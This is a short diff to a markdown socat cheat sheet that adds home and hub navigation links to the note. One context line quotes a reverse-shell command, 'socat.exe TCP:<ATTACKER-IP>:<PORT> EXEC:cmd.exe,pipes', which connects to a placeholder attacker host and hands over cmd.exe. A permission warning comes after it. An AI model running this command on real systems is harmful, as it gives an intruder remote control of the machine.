@@ -1,4 +1,5 @@
 # 🔹 Socat Cheat Sheet: Comprehensive Guide
+> 🏛️ [[🏛️ HOME]]  ·  [[🗂️ UTILS_HUB]]
 
 ## 🔥 Overview
 
@@ -196,3 +197,7 @@ socat.exe TCP:<ATTACKER-IP>:<PORT> EXEC:cmd.exe,pipes
 💀 **Use only on systems you have explicit permission to test! Unauthorized use may be illegal.**
 
 🚀 **Hack Responsibly!**
+
+---
+> [!INFO] 🗂️ Navigation
+> 🏛️ Home → [[🏛️ HOME]]  ·  [[🗂️ UTILS_HUB]]
